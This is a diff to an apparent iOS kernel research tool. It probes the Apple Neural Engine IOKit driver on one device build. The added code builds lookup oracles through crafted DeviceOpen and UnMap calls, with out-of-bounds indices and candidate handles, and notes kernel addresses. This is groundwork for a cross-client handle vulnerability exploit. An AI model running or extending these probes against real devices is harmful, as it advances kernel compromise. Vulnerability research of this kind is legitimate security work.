@@ -75,11 +75,44 @@ static uint64_t p218_handle_of(id model) {
 static uint32_t p218_oracle_unmap_oob(uint32_t conn, uint64_t hb) {
     uint8_t sinb[0xc28];
     memset(sinb, 0, sizeof(sinb));
-    memcpy(sinb + 0xc08, &hb, 8);     // handle_b (global lookup 0x8c62b90)
-    uint32_t idx = 0x1000;           // guaranteed OOB index -> pure error return before any unmap
+    // sin+0xc00 is overwritten by kernel wrapper 0x8d18050 with ClientDevice ptr (handle_a).
+    memcpy(sinb + 0xc08, &hb, 8);     // handle_b -> U+0x1890 (global lookup 0x8c62b90, verified no owner filter)
+    uint32_t cnt = 0;                // sin+0xc10 record count -> 0 (memcpy size 0 at U+0xa0; pre-gate allows <0x81)
+    memcpy(sinb + 0xc10, &cnt, 4);
+    uint32_t idx = 0x1000;           // sin+0xc14 -> U+0x189c index: OOB -> pure error return before any unmap
     memcpy(sinb + 0xc14, &idx, 4);
     size_t osz = 0;
     int kr = p_call_s(conn, 6, sinb, sizeof(sinb), NULL, &osz);
+    return (uint32_t)kr;
+}
+
+// sel 0 DeviceOpen on a FRESH type-1 connection with in+0 qword = candidate programHandle.
+// Verified on 24C65: sel0 wrapper 0x8d1b628 copies sin(136B) into sout then tail-branches to 0x8d136c8,
+// which calls attach 0x8c60310: if req+0 (programHandle) != 0, looks it up via 0x8c59eac in [driver+0x80]
+// table and on authorized attach writes sout+0x20 (programId/processId), sout+0x28, sout+0x48, sout+0x4c;
+// 0x8d136c8 also writes req+0x60 and req+0x70. We never printed those in v1 (only first32).
+static uint32_t p218_fresh_devopen_sel0(uint32_t svc, uint64_t ph, NSMutableArray<NSNumber *> *harvest) {
+    uint32_t c = 0;
+    uint32_t okr = p_open(svc, mach_task_self(), 1, &c);
+    if (okr != 0 || !c) return 0xeeee0000u | (okr & 0xffffu);
+    uint8_t din[136]; uint8_t dout[136];
+    memset(din, 0, sizeof(din)); memset(dout, 0xAA, sizeof(dout));
+    memcpy(din, &ph, 8);             // req+0 qword programHandle
+    size_t osz = sizeof(dout);
+    int kr = p_call_s(c, 0, din, sizeof(din), dout, &osz);
+    NSMutableString *nz = [NSMutableString string];
+    for (int q = 0; q < 17; q++) {
+        uint64_t v = 0; memcpy(&v, dout + q*8, 8);
+        if (v != 0) {
+            [nz appendFormat:@" +%02x=0x%llx", q*8, (unsigned long long)v];
+            if (harvest && v < 0x10000000000ULL && v != 0xaaaaaaaaaaaaaaaaULL) [harvest addObject:@(v)];
+        }
+    }
+    NSMutableString *mid = [NSMutableString string];
+    for (int j = 0x40; j < 0x80; j++) [mid appendFormat:@"%02x", dout[j]];
+    p218_log(@"  sel0 fresh DeviceOpen ph=0x%016llx -> kr=0x%08x osz=%lu soutMid=%@ nzQwords:%@",
+             (unsigned long long)ph, (unsigned)kr, (unsigned long)osz, mid, nz.length ? nz : @" (all-zero)");
+    p218_iosvc_close(&c);
     return (uint32_t)kr;
 }
 
@@ -118,8 +151,8 @@ static NSString *p218_session_hint(uint32_t conn, uint64_t h, uint8_t hintType) 
     sysctlbyname("hw.machine", machn, &lm, NULL, 0);
 
     p218_fd = open([[docs stringByAppendingPathComponent:@"p218_ane_xclient_log.txt"] UTF8String],
-                   O_CREAT | O_TRUNC | O_WRONLY, 0644);
-    p218_log(@"=== P218 ANE cross-client handle lookup oracle (unarmed, side-effect-free index-OOB probe) ===");
+                   O_CREAT | O_APPEND | O_WRONLY, 0644);
+    p218_log(@"=== P218 v2 ANE handle oracle (sel0 ph oracle + sel6 global handle_b; unarmed; self-owned handles only) ===");
     p218_log(@"IDENT device=%s os=%s hasKread=NO", machn, osv);
 
     if (strcmp(machn, "iPhone18,2") != 0 || strcmp(osv, "24C65") != 0) {
@@ -267,23 +300,65 @@ static NSString *p218_session_hint(uint32_t conn, uint64_t h, uint8_t hintType) 
         }
     }
 
-    // SessionHint sel 7 (client-scoped control, read-only)
-    if (cA && allHandles.count > 0) {
-        uint64_t h0 = allHandles[0].unsignedLongLongValue;
-        p218_log(@"SessionHint control on connA own h0=0x%llx t2: %@", (unsigned long long)h0, p218_session_hint(cA, h0, 2));
-        p218_log(@"SessionHint on connB with connA h0 t2: %@", p218_session_hint(cB ? cB : cA, h0, 2));
+    // SessionHint sel 7: static-verified on 24C65 (0x8c6f990) that handle is NEVER looked up — just copied into hint msg.
+    // Bogus handle controls prove this on device so v1's cross-conn kr=0 is explicitly marked non-evidence.
+    if (cA) {
+        uint64_t h0 = allHandles.count ? allHandles[0].unsignedLongLongValue : 0x85fc5ULL;
+        p218_log(@"SessionHint REFUTATION CONTROLS (0x8c6f990 never looks up handle): real=0x%llx bogus=0xdeadbeef zero=0",
+                 (unsigned long long)h0);
+        p218_log(@"  connA h=real   t2: %@", p218_session_hint(cA, h0, 2));
+        p218_log(@"  connA h=bogus  t2: %@", p218_session_hint(cA, 0xdeadbeefULL, 2));
+        p218_log(@"  connB h=bogus  t2: %@", p218_session_hint(cB ? cB : cA, 0xdeadbeefULL, 2));
     }
 
-    // A1 cross-client global lookup oracle via sel6 UnMap with index=0x1000 (pure lookup then OOB index reject)
+    // v2 STAGE A: sel0 DeviceOpen programHandle oracle on FRESH type-1 connections (in+0 qword = ph).
+    // Lookup 0x8c59eac in [driver+0x80] program table; bogus ph gives lookup-miss control (expect non-0 kr or 0x2f0),
+    // real kernel programHandle reaching attach returns distinct kr and/or nonzero sout fields.
+    NSMutableArray<NSNumber *> *phCands = [NSMutableArray arrayWithArray:@[@0ULL, @0xdeadbeefULL, @0xffffffffULL]];
+    for (NSNumber *n in allHandles) if (![phCands containsObject:n]) [phCands addObject:n];
+    NSString *extraP = [docs stringByAppendingPathComponent:@"p218_extra_handles.plist"];
+    if ([NSFileManager.defaultManager fileExistsAtPath:extraP]) {
+        id pl = [NSPropertyListSerialization propertyListWithData:[NSData dataWithContentsOfFile:extraP] options:0 format:nil error:nil];
+        if ([pl isKindOfClass:[NSArray class]]) {
+            for (id e in (NSArray *)pl) {
+                uint64_t v = [e isKindOfClass:[NSString class]] ? strtoull(((NSString *)e).UTF8String, NULL, 0) : [e unsignedLongLongValue];
+                NSNumber *nn = @(v);
+                if (v && ![phCands containsObject:nn]) [phCands addObject:nn];
+            }
+        }
+        p218_log(@"Loaded AFC p218_extra_handles.plist -> phCands count=%lu", (unsigned long)phCands.count);
+    }
+    if (phCands.count > 32) [phCands removeObjectsInRange:NSMakeRange(32, phCands.count - 32)];
+
+    NSMutableArray<NSNumber *> *harvest = [NSMutableArray array];
+    p218_log(@"STAGE A: running sel0 fresh DeviceOpen programHandle oracle on %lu candidates...", (unsigned long)phCands.count);
+    NSMutableDictionary<NSString *, NSMutableArray<NSNumber *> *> *krGroups = [NSMutableDictionary dictionary];
+    for (NSUInteger i = 0; i < phCands.count; i++) {
+        uint64_t ph = phCands[i].unsignedLongLongValue;
+        uint32_t kr = p218_fresh_devopen_sel0(svc, ph, harvest);
+        NSString *ks = [NSString stringWithFormat:@"%u", kr];
+        NSMutableArray<NSNumber *> *g = krGroups[ks];
+        if (!g) { g = [NSMutableArray array]; krGroups[ks] = g; }
+        [g addObject:@(ph)];
+    }
+    for (NSString *k in krGroups) {
+        NSArray<NSNumber *> *g = krGroups[k];
+        NSMutableString *hs = [NSMutableString string];
+        for (NSUInteger j = 0; j < g.count && j < 8; j++) [hs appendFormat:@" 0x%llx", (unsigned long long)g[j].unsignedLongLongValue];
+        p218_log(@"  sel0 kr=0x%08x group (count=%lu):%@", (unsigned)k.intValue, (unsigned long)g.count, hs);
+    }
+
+    // A1 global lookup oracle via sel6 UnMap: combine minted handles + v1 devOpen qwords + harvested sel0 phCands/sout values
     NSMutableSet<NSNumber *> *candSet = [NSMutableSet set];
     for (NSNumber *n in allHandles) [candSet addObject:n];
     for (NSString *s in devOpenQwords) {
         unsigned long long v = strtoull(s.UTF8String, NULL, 10);
         if (v) [candSet addObject:@(v)];
     }
-    // Fixed sentinels + own handles in deterministic order
+    for (NSNumber *n in harvest) if (n.unsignedLongLongValue) [candSet addObject:n];
     NSMutableArray<NSNumber *> *ordered = [NSMutableArray arrayWithArray:@[@0ULL, @1ULL, @0xdeadbeefULL, @0xdeadbeefcafebabeULL]];
     for (NSNumber *n in candSet) if (![ordered containsObject:n]) [ordered addObject:n];
+    if (ordered.count > 64) [ordered removeObjectsInRange:NSMakeRange(64, ordered.count - 64)];
 
     p218_log(@"Running UnMap lookup oracle on %lu candidate handle_b values (index=0x1000 OOB -> no unmap possible)...", (unsigned long)ordered.count);
     int hitA = 0, hitB = 0, hitT4 = 0;
